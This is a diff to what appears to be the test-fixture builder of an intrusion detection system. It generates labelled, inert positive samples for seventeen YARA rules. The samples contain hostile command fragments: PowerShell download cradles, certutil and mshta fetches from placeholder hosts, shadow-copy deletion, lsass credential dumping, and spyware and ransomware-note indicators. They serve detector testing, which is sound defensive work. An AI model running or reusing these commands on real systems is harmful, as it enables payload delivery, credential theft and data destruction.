@@ -204,145 +204,75 @@ def build_ml_training_baseline() -> Tuple[List[Dict[str, Any]], List[List[Dict[s
 
 
 def build_group_a_yara_positives() -> List[Dict[str, Any]]:
-    """Group A: Inert test fixtures matching distinct active YARA rule families."""
-    return [
-        {
-            "id": "A01_ps_download_cradle",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_SCRIPT_PS_DOWNLOAD_CRADLE_01",
-            "expected_category": "scripts",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert marker text combining hidden powershell + WebClient DownloadString + IEX.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_SCRIPT_PS_DOWNLOAD_CRADLE_01"},
-            "filename": "inert_ps_cradle.txt",
-            "content": (
-                "# SYNTHETIC INERT HIDS TEST FIXTURE (NON-EXECUTABLE)\n"
-                "powershell.exe -NoProfile -WindowStyle Hidden "
-                "-Command \"Invoke-Expression (New-Object System.Net.WebClient).DownloadString('http://192.0.2.10/inert_stage.txt')\"\n"
-            ),
-        },
-        {
-            "id": "A02_ps_encoded_cmd",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_SCRIPT_OBFUSCATED_ENCODED_01",
-            "expected_category": "scripts",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert marker text containing powershell + explicit -EncodedCommand flag.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_SCRIPT_OBFUSCATED_ENCODED_01"},
-            "filename": "inert_ps_encoded.txt",
-            "content": (
-                "# SYNTHETIC INERT HIDS TEST FIXTURE (NON-EXECUTABLE)\n"
-                "powershell.exe -WindowStyle Hidden -EncodedCommand UABhAHkAbABvAGEAZAA=\n"
-                "FromBase64String marker simulation\n"
-            ),
-        },
-        {
-            "id": "A03_pe_injection_markers",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_PE_PROCESS_INJECTION_LOADER_01",
-            "expected_category": "pe_files",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert MZ header + injection API string tokens for YARA PE rule coverage.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_PE_PROCESS_INJECTION_LOADER_01"},
-            "filename": "inert_pe_marker.bin",
-            "content": "MZ_INERT_FIXTURE VirtualAlloc WriteProcessMemory CreateRemoteThread SYNTHETIC_ONLY",
-        },
-        {
-            "id": "A04_ransom_inhibit_recovery",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_RANSOMWARE_INHIBIT_RECOVERY_01",
-            "expected_category": "ransomware",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert fixture containing vssadmin shadow-copy deletion marker string.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_RANSOMWARE_INHIBIT_RECOVERY_01"},
-            "filename": "inert_recovery_inhibit.txt",
-            "content": "# SYNTHETIC INERT TEST\nvssadmin.exe delete shadows /all /quiet\n",
-        },
-        {
-            "id": "A05_credential_dump",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_CREDENTIAL_ACCESS_DUMP_01",
-            "expected_category": "credentials",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert fixture containing sekurlsa::logonpasswords credential-dump marker.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_CREDENTIAL_ACCESS_DUMP_01"},
-            "filename": "inert_cred_dump.txt",
-            "content": "# SYNTHETIC INERT TEST\ncomsvcs.dll MiniDump lsass.exe sekurlsa::logonpasswords\n",
-        },
-        {
-            "id": "A06_lolbas_dropper",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_DROPPER_LOLBAS_UTILITIES_01",
-            "expected_category": "droppers",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert LOLBAS certutil -urlcache remote HTTP marker.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_DROPPER_LOLBAS_UTILITIES_01"},
-            "filename": "inert_lolbas_certutil.txt",
-            "content": "# SYNTHETIC INERT TEST\ncertutil.exe -urlcache -split -f https://example.invalid/inert.dat C:\\Temp\\inert.dat\n",
-        },
-        {
-            "id": "A07_spyware_keylogger",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_SPYWARE_KEYLOG_EXFIL_01",
-            "expected_category": "spyware",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert spyware marker combining keylog capture API with WinHttpSendRequest.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_SPYWARE_KEYLOG_EXFIL_01"},
-            "filename": "inert_spyware_marker.txt",
-            "content": "# SYNTHETIC INERT TEST\nGetAsyncKeyState keylog WinHttpSendRequest\n",
-        },
-        {
-            "id": "A08_trojan_downloader",
-            "group": "A_yara_positives",
-            "partition": "eval",
-            "host_group": "Host-Eval-B",
-            "time_period": "T2_eval",
-            "label": "malicious_synthetic_marker",
-            "expected_detector": "yara",
-            "expected_rule": "RULE_TROJAN_DOWNLOAD_EXECUTE_01",
-            "expected_category": "trojans",
-            "expected_behavior": "alert_and_skip_ml",
-            "rationale": "Inert trojan marker pairing URLDownloadToFile with CreateProcess.",
-            "expected_provenance": {"detection_source": "yara", "rule": "RULE_TROJAN_DOWNLOAD_EXECUTE_01"},
-            "filename": "inert_trojan_dl.txt",
-            "content": "# SYNTHETIC INERT TEST\nURLDownloadToFile CreateProcess\n",
-        },
-    ]
+    """Build five inert positive fixtures for every active YARA rule."""
+    variants = {
+        "RULE_SCRIPT_PS_DOWNLOAD_CRADLE_01": [
+            "powershell.exe -NoProfile -WindowStyle Hidden -Command Invoke-Expression Net.WebClient DownloadString",
+            "POWERSHELL -w hidden -nop IEX DownloadString System.Net.WebClient",
+            "powershell -NoProfile -EncodedCommand none; Invoke-Expression; DownloadString Net.WebClient",
+            "PowerShell.exe -WindowStyle hidden IEX (New-Object Net.WebClient).DownloadString",
+            "powershell -nop -w hidden IEX DownloadString Net.WebClient",
+        ],
+        "RULE_SCRIPT_OBFUSCATED_ENCODED_01": ["powershell.exe -EncodedCommand UABhAHk=", "POWERSHELL -enc ZQB4AGUA", "powershell -encodedcommand synthetic", "powershell.exe -enc ZXhlY3V0ZQ==", "POWERSHELL -w hidden -enc QUI="],
+        "RULE_SCRIPT_GENERIC_DOWNLOADER_01": ["IEX DownloadString Net.WebClient", "Invoke-Expression DownloadString System.Net.WebClient", "iex (New-Object Net.WebClient).DownloadString", "IEX; DownloadString; Net.WebClient", "Invoke-Expression DownloadString Net.WebClient"],
+        "RULE_PE_PROCESS_INJECTION_LOADER_01": ["MZ VirtualAlloc WriteProcessMemory CreateRemoteThread", "MZ NtUnmapViewOfSection VirtualAlloc WriteProcessMemory", "MZ VirtualAllocEx WriteProcessMemory CreateRemoteThread", "MZ VirtualAlloc WriteProcessMemory CreateRemoteThread", "MZ NtUnmapViewOfSection VirtualAlloc WriteProcessMemory"],
+        "RULE_PE_SUSPICIOUS_TOOL_MARKERS_01": ["MZ mimikatz synthetic", "MZ cobaltstrike synthetic", "MZ meterpreter synthetic", "MZ empire agent synthetic", "MZ powershell_empire synthetic"],
+        "RULE_PERSISTENCE_STARTUP_AUTORUN_01": [r"CurrentVersion\Run powershell.exe", r"CurrentVersion\RunOnce cmd.exe /c", r"Programs\Startup wscript.exe", r"schtasks.exe /create powershell.exe", r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run %TEMP%\sample.js"],
+        "RULE_CREDENTIAL_ACCESS_DUMP_01": ["sekurlsa::logonpasswords", "procdump.exe lsass.exe", "comsvcs.dll MiniDump", "reg.exe save hklm\\sam", "lsass.exe MiniDumpWriteDump"],
+        "RULE_RANSOMWARE_INHIBIT_RECOVERY_01": ["vssadmin.exe delete shadows /all /quiet", "bcdedit /set {default} bootstatuspolicy ignoreallfailures", "bcdedit /set {default} recoveryenabled no", "wbadmin delete catalog -quiet", "vssadmin delete shadows /quiet"],
+        "RULE_RANSOMWARE_NOTE_INDICATORS_01": ["readme_for_your_files your files have been encrypted", "paybitcoin .onion", "decrypt your files .onion", "your files have been encrypted paybitcoin", "readme_for_your_files decrypt your files"],
+        "RULE_DROPPER_LOLBAS_UTILITIES_01": ["certutil.exe -urlcache -split -f https://example.invalid/a", "bitsadmin.exe /transfer job https://example.invalid/b", "mshta.exe https://example.invalid/c", "mshta.exe vbscript:synthetic", "regsvr32.exe /s /u /i:https://example.invalid/d"],
+        "RULE_OFFENSIVE_TOOLING_NAMES_01": ["mimikatz.exe synthetic", "bloodhound.exe synthetic", "cobaltstrike synthetic", "meterpreter synthetic", "mimikatz cobaltstrike meterpreter"],
+        "RULE_SPYWARE_BROWSER_CREDENTIAL_THEFT_01": ["Login Data Local State CryptUnprotectData", "Chrome Login Data Local State CryptUnprotectData", "logins.json key4.db sqlite3_open", "Firefox logins.json key4.db sqlite3_open", "Login Data CryptUnprotectData Local State"],
+        "RULE_SPYWARE_KEYLOG_EXFIL_01": ["GetAsyncKeyState keylog WinHttpSendRequest", "SetWindowsHookEx keylog smtp", "GetAsyncKeyState keylog connect", "SetWindowsHookEx keylog WinHttpSendRequest", "keylog smtp GetAsyncKeyState"],
+        "RULE_TROJAN_REMOTE_ACCESS_01": ["CreateProcessA InternetOpenUrl CurrentVersion\\Run", "ShellExecute WinHttpConnect schtasks /create", "CreateProcessA WinHttpConnect CurrentVersion\\Run", "ShellExecute InternetOpenUrl schtasks /create", "CreateProcessA InternetOpenUrl schtasks /create"],
+        "RULE_TROJAN_DOWNLOAD_EXECUTE_01": ["URLDownloadToFile CreateProcess", "DownloadFile Invoke-Expression", "URLDownloadToFile ShellExecute", "DownloadFile CreateProcess", "URLDownloadToFile Invoke-Expression"],
+        "RULE_ANDROID_SMS_SPYWARE_01": [
+            "android.provider.Telephony.SMS_RECEIVED android.permission.SEND_SMS android.permission.READ_SMS DexClassLoader",
+            "android.provider.Telephony.SMS_RECEIVED android.permission.SEND_SMS android.permission.READ_SMS HttpURLConnection",
+            "android.permission.SEND_SMS android.provider.Telephony.SMS_RECEIVED android.permission.READ_SMS DexClassLoader",
+            "android.permission.READ_SMS DexClassLoader android.provider.Telephony.SMS_RECEIVED android.permission.SEND_SMS",
+            "android.permission.SEND_SMS android.permission.READ_SMS android.provider.Telephony.SMS_RECEIVED HttpURLConnection",
+        ],
+        "RULE_ANDROID_DYNAMIC_PAYLOAD_01": [
+            "DexClassLoader android.permission.BIND_ACCESSIBILITY_SERVICE android.permission.SYSTEM_ALERT_WINDOW",
+            "PathClassLoader android.permission.SYSTEM_ALERT_WINDOW android.intent.action.BOOT_COMPLETED",
+            "DexClassLoader android.permission.SYSTEM_ALERT_WINDOW android.intent.action.BOOT_COMPLETED",
+            "PathClassLoader android.permission.BIND_ACCESSIBILITY_SERVICE android.permission.SYSTEM_ALERT_WINDOW",
+            "DexClassLoader android.permission.BIND_ACCESSIBILITY_SERVICE android.permission.SYSTEM_ALERT_WINDOW android.intent.action.BOOT_COMPLETED",
+        ],
+    }
+    categories = {
+        "RULE_SCRIPT_PS_DOWNLOAD_CRADLE_01": "scripts", "RULE_SCRIPT_OBFUSCATED_ENCODED_01": "scripts", "RULE_SCRIPT_GENERIC_DOWNLOADER_01": "scripts",
+        "RULE_PE_PROCESS_INJECTION_LOADER_01": "pe_files", "RULE_PE_SUSPICIOUS_TOOL_MARKERS_01": "pe_files",
+        "RULE_PERSISTENCE_STARTUP_AUTORUN_01": "persistence", "RULE_CREDENTIAL_ACCESS_DUMP_01": "credentials",
+        "RULE_RANSOMWARE_INHIBIT_RECOVERY_01": "ransomware", "RULE_RANSOMWARE_NOTE_INDICATORS_01": "ransomware",
+        "RULE_DROPPER_LOLBAS_UTILITIES_01": "droppers", "RULE_OFFENSIVE_TOOLING_NAMES_01": "tooling",
+        "RULE_SPYWARE_BROWSER_CREDENTIAL_THEFT_01": "spyware", "RULE_SPYWARE_KEYLOG_EXFIL_01": "spyware",
+        "RULE_TROJAN_REMOTE_ACCESS_01": "trojans", "RULE_TROJAN_DOWNLOAD_EXECUTE_01": "trojans",
+        "RULE_ANDROID_SMS_SPYWARE_01": "android_malware", "RULE_ANDROID_DYNAMIC_PAYLOAD_01": "android_malware",
+    }
+    records = []
+    for rule_index, (rule, contents) in enumerate(variants.items(), start=1):
+        for variant_index, content in enumerate(contents, start=1):
+            fixture_content = (
+                "MZ# SYNTHETIC INERT HIDS TEST FIXTURE (NON-EXECUTABLE)\n" + content[2:] + "\n"
+                if rule.startswith("RULE_PE_")
+                else "# SYNTHETIC INERT HIDS TEST FIXTURE (NON-EXECUTABLE)\n" + content + "\n"
+            )
+            records.append({
+                "id": f"A{rule_index:02d}_{variant_index}_inert",
+                "group": "A_yara_positives", "partition": "eval",
+                "host_group": "Host-Eval-B", "time_period": "T2_eval",
+                "label": "malicious_synthetic_marker", "expected_detector": "yara",
+                "expected_rule": rule, "expected_category": categories[rule],
+                "expected_behavior": "alert_and_skip_ml",
+                "rationale": f"Inert synthetic positive variant {variant_index} for {rule}.",
+                "expected_provenance": {"detection_source": "yara", "rule": rule},
+                "filename": f"inert_{rule.lower()}_{variant_index}.txt",
+                "content": fixture_content,
+            })
+    return records
 
 
 def build_group_b_yara_hard_negatives() -> List[Dict[str, Any]]:
